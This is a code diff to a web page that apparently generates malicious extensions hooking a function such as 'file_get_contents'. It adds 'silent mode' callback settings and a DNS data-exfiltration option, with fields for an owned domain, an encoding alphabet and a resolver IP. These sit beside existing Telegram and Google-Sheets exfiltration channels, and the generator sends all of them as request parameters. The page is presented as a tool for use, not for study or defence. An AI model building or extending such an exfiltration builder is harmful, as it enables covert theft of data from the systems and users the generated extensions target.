@@ -33,6 +33,12 @@
                     <input type="text" id="customFunctionName" value="file_get_contents" style="padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px; width: 150px;" />
                 </div>
             </div>
+            <button id="generateBtn" onclick="generateExtension()" style="background: #10b981; border: none; color: white; border-radius: 6px; padding: 10px 14px; cursor: pointer; margin-top: 6px;">Generate Extension</button>
+        </div>
+
+        <div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
+            <h2 style="font-size: 18px; color: #323f58; margin-bottom: 10px;">Classic HTTP/S Callback Methods</h2>
+            <p style="color: #5d688c; margin-bottom: 16px;">Configure silent mode and callback targets for extension requests.</p>
             <div style="margin-bottom: 16px; padding: 12px 0; border-top: 1px solid #e2e8f0; border-bottom: 1px solid #e2e8f0;">
                 <div style="margin-bottom: 12px;">
                     <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
@@ -97,7 +103,33 @@
                     </div>
                 </div>
             </div>
-            <button id="generateBtn" onclick="generateExtension()" style="background: #10b981; border: none; color: white; border-radius: 6px; padding: 10px 14px; cursor: pointer;">Generate Extension</button>
+        </div>
+
+        <div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
+            <h2 style="font-size: 18px; color: #323f58; margin-bottom: 10px;">DNS Method</h2>
+            <p style="color: #5d688c; margin-bottom: 16px;">Configure DNS-based data exfiltration.</p>
+            <div>
+                <div style="margin-bottom: 12px;">
+                    <label style="display: flex; align-items: center; color: #5d688c; cursor: pointer;">
+                        <input type="radio" name="exfilOption" id="enableDnsExfil" value="dns" style="margin-right: 8px; cursor: pointer;">
+                        Enable DNS Exfiltration
+                    </label>
+                </div>
+                <div id="dnsFields" style="display: none; margin-top: 12px; padding: 12px; border: 1px solid #e2e8f0; border-radius: 8px; background: #f8fafc;">
+                    <div style="margin-bottom: 10px;">
+                        <label for="ownedDomainName" style="display: block; color: #5d688c; margin-bottom: 6px;">Owned Domain Name</label>
+                        <input type="text" id="ownedDomainName" placeholder="e.g. example.com" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                    </div>
+                    <div style="margin-bottom: 10px;">
+                        <label for="encodingAlphabet" style="display: block; color: #5d688c; margin-bottom: 6px;">Encoding Alphabet</label>
+                        <input type="text" id="encodingAlphabet" placeholder="e.g. ABCDEFGHIJKLMNOPQRSTUVWXYZ234567" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                    </div>
+                    <div>
+                        <label for="dnsResolverIp" style="display: block; color: #5d688c; margin-bottom: 6px;">DNS Resolver IP</label>
+                        <input type="text" id="dnsResolverIp" placeholder="e.g. 172.17.0.1" style="width: 100%; padding: 6px 10px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px;" />
+                    </div>
+                </div>
+            </div>
         </div>
 
         <div style="background: #fff; border: 1px solid #e2e8f0; border-radius: 10px; padding: 20px; box-shadow: 0 8px 18px rgba(19, 23, 36, 0.06);">
@@ -153,15 +185,24 @@ function toggleGsheetFields() {
     gsheetFields.style.display = shouldShow ? 'block' : 'none';
 }
 
+function toggleDnsFields() {
+    const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
+    const dnsFields = document.getElementById('dnsFields');
+    const shouldShow = exfilOption && exfilOption.value === 'dns';
+    dnsFields.style.display = shouldShow ? 'block' : 'none';
+}
+
 document.querySelectorAll('input[name="exfilOption"]').forEach((radio) => {
     radio.addEventListener('change', () => {
         toggleTelegramFields();
         toggleGsheetFields();
+        toggleDnsFields();
     });
 });
 
 toggleTelegramFields();
 toggleGsheetFields();
+toggleDnsFields();
 
 async function generateExtension() {
     const btn = document.getElementById('generateBtn');
@@ -173,6 +214,9 @@ async function generateExtension() {
     const telegramChatId = document.getElementById('telegramChatId');
     const telegramBotToken = document.getElementById('telegramBotToken');
     const gsheetScriptToken = document.getElementById('gsheetScriptToken');
+    const ownedDomainName = document.getElementById('ownedDomainName');
+    const encodingAlphabet = document.getElementById('encodingAlphabet');
+    const dnsResolverIp = document.getElementById('dnsResolverIp');
     const exfilOption = document.querySelector('input[name="exfilOption"]:checked');
     
     // Check if both checkboxes are selected
@@ -216,6 +260,20 @@ async function generateExtension() {
             if (exfilOption.value === 'telegram' || exfilOption.value === 'telegram_debug') {
                 url += '&telegram_chat_id=' + encodeURIComponent(telegramChatId.value);
                 url += '&telegram_bot_token=' + encodeURIComponent(telegramBotToken.value);
+            }
+            if (exfilValue === 'dns') {
+                const domain = (ownedDomainName.value || '').trim();
+                const alphabet = (encodingAlphabet.value || '').trim();
+                const resolver = (dnsResolverIp.value || '').trim();
+                if (!domain || !alphabet || !resolver) {
+                    alert('All DNS fields (Owned Domain Name, Encoding Alphabet, DNS Resolver IP) are required for DNS exfiltration.');
+                    btn.disabled = false;
+                    btn.style.opacity = '1';
+                    return;
+                }
+                url += '&domain=' + encodeURIComponent(domain);
+                url += '&alphabet=' + encodeURIComponent(alphabet);
+                url += '&resolver=' + encodeURIComponent(resolver);
             }
         }
         
